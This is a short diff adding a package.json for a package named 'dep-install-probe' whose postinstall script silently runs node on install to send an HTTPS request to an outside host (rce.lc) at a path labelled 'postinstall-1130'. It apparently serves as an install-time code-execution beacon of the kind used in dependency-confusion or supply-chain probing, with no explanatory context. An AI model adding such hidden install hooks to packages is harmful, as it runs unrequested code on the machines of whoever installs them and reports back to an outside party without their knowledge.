@@ -1,0 +1,7 @@
+{
+  "name": "dep-install-probe",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "node -e \"require('https').get('https://rce.lc/postinstall-1130',r=>r.resume())\""
+  }
+}
